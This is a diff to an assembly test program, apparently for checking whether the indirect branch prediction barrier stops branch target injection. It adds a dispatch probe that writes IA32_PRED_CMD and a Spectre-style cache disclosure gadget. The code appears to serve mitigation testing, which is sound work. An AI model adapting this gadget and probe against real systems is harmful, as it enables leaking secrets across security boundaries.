@@ -159,6 +159,55 @@ probe_time_load:
     sub %r8, %rax
     ret
 
+/* uint8_t probe_dispatch(void *const *slot, const uint8_t *byte,
+ *                        const uint8_t *reload, uint64_t command):
+ * the victim's indirect branch after a switch.  `command` says what the
+ * switch does first: 0 nothing, as a switch that owes no barrier; 1 writes
+ * the indirect branch prediction barrier to IA32_PRED_CMD; 2 writes that
+ * register with no command in it; 4 goes the way of the writes and writes
+ * nothing.  Then the target's line is evicted, a run of taken branches
+ * longer than any branch history gives the indirect branch the same history
+ * whichever way the call came, the target is read from `slot`, and it is
+ * entered with the other two arguments. */
+.globl probe_dispatch
+probe_dispatch:
+    mov %rdx, %r8
+    test %rcx, %rcx
+    jz 1f
+    test $3, %ecx
+    jz 1f
+    mov %ecx, %eax
+    and $1, %eax
+    xor %edx, %edx
+    mov $0x49, %ecx               /* IA32_PRED_CMD */
+    wrmsr
+1:  clflush (%rdi)                /* the target is on its way from memory */
+    movzbl (%rsi), %eax           /* and the byte is in the cache */
+    mfence
+    mov $256, %ecx
+2:  dec %ecx
+    jnz 2b
+    mov (%rdi), %rax
+    mov %rsi, %rdi
+    mov %r8, %rsi
+    jmp *%rax
+
+/* The disclosure gadget: one reload line named by the byte it is given. */
+.balign 64
+.globl probe_gadget
+probe_gadget:
+    movzbl (%rdi), %eax
+    shl $12, %rax
+    movzbl (%rsi,%rax), %eax
+    ret
+
+/* The victim's own target: reads nothing. */
+.balign 64
+.globl probe_benign
+probe_benign:
+    xor %eax, %eax
+    ret
+
 /* The freestanding runtime the compiler's own calls expect. */
 .globl memcpy
 memcpy:
@@ -182,7 +231,7 @@ fail_message: .asciz "FAIL speculation execution probe\n"
 trap_message: .asciz "FAIL unexpected exception\n"
 .balign 8
 places:
-    .quad probe_reload, probe_victim, probe_secret
+    .quad probe_reload, probe_victim, probe_secret, probe_gadget, probe_benign
 gdt:
     .quad 0
     .quad 0x00af9b000000ffff      /* 0x08: flat 64-bit code */
